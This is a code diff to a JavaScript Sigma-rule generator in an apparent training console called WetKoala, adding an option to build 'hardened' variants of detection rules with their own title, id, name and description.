@@ -2959,15 +3115,16 @@ function wireEnv(d){
 /* ============ Sigma ============ */
 const RULE_DATE="2026-12-13";
 function ruleName(id,d){return "wk_"+id.toLowerCase().replace('.','_')+"_"+d.seedStr.toLowerCase().replace(/[^a-z0-9]/g,'').slice(0,12);}
-function buildSigma(id,d){
-  const p=DET[id],t=T(id),s=d.flat.find(x=>x.id===id);const tac=(s?s.tac:(TT[id]||['execution'])[0]);
+/* hard=true builds the hardened version from HARD[id] (08b_variants.js), with its own id and name. */
+function buildSigma(id,d,hard){
+  const p=hard?Object.assign({},DET[id],HARD[id]):DET[id],t=T(id),s=d.flat.find(x=>x.id===id);const tac=(s?s.tac:(TT[id]||['execution'])[0]);
   const ls=Object.entries(p.ls).map(([k,v])=>`    ${k}: ${v}`).join('\n');
   const det=fill(p.det,d.ctx).split('\n').map(l=>'    '+l).join('\n');
-  return `title: ${t.nm} - ${id} (WetKoala training)
-id: ${uuidFrom(d.seedStr+'|'+id)}
-name: ${ruleName(id,d)}
+  return `title: ${t.nm} - ${id}${hard?' hardened':''} (WetKoala training)
+id: ${uuidFrom(d.seedStr+(hard?'|hard|':'|')+id)}
+name: ${ruleName(id,d)}${hard?'_hard':''}
 status: experimental
-description: Training detection for behavior consistent with ${t.nm} (${id}) from a fictional WetKoala scenario. Validate and tune before production use.
+description: ${hard?'Hardened version of '+ruleName(id,d)+'. ':''}Training detection for behavior consistent with ${t.nm} (${id}) from a fictional WetKoala scenario. Validate and tune before production use.
 references:
     - ${attackURL(id)}
 author: WetKoala Emulation Console (synthetic)
